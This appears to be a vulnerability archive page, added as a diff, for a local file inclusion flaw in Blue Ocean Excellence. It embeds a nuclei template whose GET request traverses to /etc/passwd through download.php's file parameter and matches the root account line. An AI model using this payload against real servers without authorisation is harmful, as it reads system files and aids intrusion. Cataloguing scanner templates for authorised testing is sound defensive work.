@@ -1,0 +1,81 @@
+---
+title: 'blue-ocean-excellence-lfi: Blue Ocean Excellence - Local File Inclusion'
+cve: ''
+severity: 高危
+type: ''
+product: Blue Ocean Excellence
+published: '2025-08-01'
+poc: Public
+language: yaml
+source: https://github.com/projectdiscovery/nuclei-templates/blob/main/http/vulnerabilities/other/blue-ocean-excellence-lfi.yaml
+biupoc_url: https://poc.biu.life/ti/9aF7yVg3_3Bc0XS9DDjky3nVrWcInRiI866jygk226YmO771gT2f6B1OvED4gKrzyMwwLeVkd_YpgigRF_9ue33amcKpmeUb2Sk-aY-HqTqHqM_j
+references:
+- https://github.com/projectdiscovery/nuclei-templates/blob/main/vulnerabilities/other/blue-ocean-excellence-lfi.yaml
+- https://pentest-tools.com/vulnerabilities-exploits/blue-ocean-excellence-local-file-inclusion_25213
+- https://github.com/0xmaximus/final_freaking_nuclei_templates/blob/main/blue-ocean-excellence-lfi.yaml
+- https://newreleases.io/project/github/projectdiscovery/nuclei-templates/release/v8.3.2
+---
+
+# blue-ocean-excellence-lfi: Blue Ocean Excellence - Local File Inclusion
+
+> 数据来源：[BiuPoC](https://poc.biu.life/ti/9aF7yVg3_3Bc0XS9DDjky3nVrWcInRiI866jygk226YmO771gT2f6B1OvED4gKrzyMwwLeVkd_YpgigRF_9ue33amcKpmeUb2Sk-aY-HqTqHqM_j) ｜ 归档时间：2026-12-09
+> 仅用于安全研究与授权测试，请勿用于未授权访问。
+
+## 概要
+
+- **危害等级**：高危
+- **影响产品**：Blue Ocean Excellence
+- **收录日期**：2025-08-01
+- **PoC 状态**：Public
+
+## 描述
+
+Blue Ocean Excellence is vulnerable to local file inclusion.
+
+## PoC
+
+```yaml
+id: blue-ocean-excellence-lfi
+
+info:
+  name: Blue Ocean Excellence - Local File Inclusion
+  author: pikpikcu
+  severity: high
+  description: Blue Ocean Excellence is vulnerable to local file inclusion.
+  reference:
+    - https://blog.csdn.net/qq_41901122/article/details/116786883
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+    cvss-score: 7.5
+    cwe-id: CWE-23
+  metadata:
+    max-request: 1
+  tags: blue-ocean,lfi,vuln
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/download.php?file=../../../../../etc/passwd"
+
+    matchers-condition: and
+    matchers:
+      - type: regex
+        regex:
+          - "toor:[x*]:0:0"
+
+      - type: status
+        status:
+          - 200
+# digest: 4b0a00483046022100d127610df56ec4dc4f2d20d81424ed0c661d85ff7df5a68cd726f98e518f885e022100d8413417a016226eda3e13175525f7627250fb9667fa7749495c75fdd9e65d77:922c64590222798bb761d5b6d8e72950
+```
+
+独立文件：[`pocs/2025/2025_blue-ocean-excellence-lfi-blue-ocean-excellence-local-file-inclusion.yaml`](../../pocs/2025/2025_blue-ocean-excellence-lfi-blue-ocean-excellence-local-file-inclusion.yaml)
+
+
+## 参考链接
+
+- 来源：https://github.com/projectdiscovery/nuclei-templates/blob/main/http/vulnerabilities/other/blue-ocean-excellence-lfi.yaml
+- https://github.com/projectdiscovery/nuclei-templates/blob/main/vulnerabilities/other/blue-ocean-excellence-lfi.yaml
+- https://pentest-tools.com/vulnerabilities-exploits/blue-ocean-excellence-local-file-inclusion_25213
+- https://github.com/0xmaximus/final_freaking_nuclei_templates/blob/main/blue-ocean-excellence-lfi.yaml
+- https://newreleases.io/project/github/projectdiscovery/nuclei-templates/release/v8.3.2
